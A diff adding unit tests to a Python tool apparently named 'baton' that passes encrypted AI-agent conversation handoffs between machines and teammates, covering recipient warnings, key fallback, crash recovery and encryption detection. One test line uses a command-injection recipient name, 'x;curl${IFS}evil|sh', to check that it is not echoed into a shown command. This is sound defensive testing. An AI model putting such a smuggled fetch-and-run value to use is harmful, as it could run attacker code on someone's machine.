@@ -1217,7 +1217,11 @@ class Hardening(unittest.TestCase):
         self.assertEqual((keys, info), ([self.K1, self.K2], ["leo", "eli"]))
         self.assertIn("eli", said)                              # never without saying so
         self.assertIn("baton keys trust eli", said)
+        self.assertNotIn("never sent", said)                    # it's said each time, so it has to stay true
         self.assertEqual(baton.load_known_keys(), {})           # nobody vouched for that key yet
+        many = {"p%d" % n: self.K2 for n in range(8)}
+        said = self.plan_with(many)[2]
+        self.assertEqual([w for w in many if not baton.re.search(r"\b%s\b" % w, said)], [])     # each one who can read it
         # known, with another machine of yours approved: used to be refused as "eli can't open an encrypted handoff yet"
         keys, info, _ = self.plan_with({"leo": self.K3, "eli": self.K2}, {"leo": {"m": self.K3}, "eli": {"m": self.K2}})
         self.assertEqual((keys, info), ([self.K1, self.K3, self.K2], ["leo", "eli"]))
@@ -1229,6 +1233,11 @@ class Hardening(unittest.TestCase):
             keys, info, said = self.plan_with({"eli": self.K2, "ghost": self.K3}, known, senders)
             self.assertEqual((keys, info), ([self.K1, self.K2], ["leo", "eli"]))
             self.assertIn("ghost", said)
+        # eli has handed off here without a key: encrypting to ghost alone would lock eli out, so it goes as before
+        keys, why, _ = self.plan_with({"ghost": self.K3}, senders=("eli",))
+        self.assertIsNone(keys)
+        self.assertIn("eli has no key baton can use yet, and ghost is new here", why)
+        self.assertFalse(why.startswith((baton.NOT_IN_THE_OPEN, baton.WHO_IS_IT_FOR)), why)
         keys, _, said = self.plan_with({"x;curl${IFS}evil|sh": self.K3})     # the name goes into a command we show
         self.assertIsNone(keys)
         self.assertNotIn("curl", said)
@@ -2362,6 +2371,24 @@ class SetupPublishesYourKey(unittest.TestCase):
         self.baton(desk, *push)
         self.assertNotIn("session.jsonl", self.session_files("sam"))
         self.assertNotEqual(self.session_commit("sam"), sent)
+
+    def test_a_pull_that_crashes_still_remembers_the_conversation_came_encrypted(self):
+        laptop, desk = self.clone("laptop"), self.clone("desk")
+        for app in (laptop, desk):
+            self.baton(app, "setup", "--name", "sam")
+        self.work(laptop)
+        self.approve_machine(laptop, desk)
+        self.baton(laptop, "push", "--session", self.SID, "--yes")
+        for into, push in (((), ("--session", self.SID)), (("--into", "codex", "--no-launch"), ("--agent", "codex"))):
+            shutil.rmtree(str(desk.parent / ".baton" / "state"), ignore_errors=True)
+            self.baton(desk, "pull", "--mine", "--force", *into, ok=False, BATON_CRASH_AT="pull:after-import")
+            self.assertIn(baton.NOT_IN_THE_OPEN, self.baton(desk, "push", *push, "--yes", ok=False))
+
+    def test_a_handoff_counts_as_encrypted_unless_its_plainly_not(self):
+        for found, meta, want in ((False, {}, True), (False, {"encrypted": {"to": []}}, True),     # git couldn't say
+                                  (True, {"encrypted": {"to": []}}, True), (True, {}, False)):
+            with mock.patch.object(baton, "git_ok", return_value=found):
+                self.assertEqual(baton.came_encrypted("/nowhere", "ref", meta), want, (found, meta))
 
     def test_a_teammates_encrypted_conversation_goes_only_to_someone_with_a_key(self):
         cory, dana = self.clone("cory"), self.clone("dana")
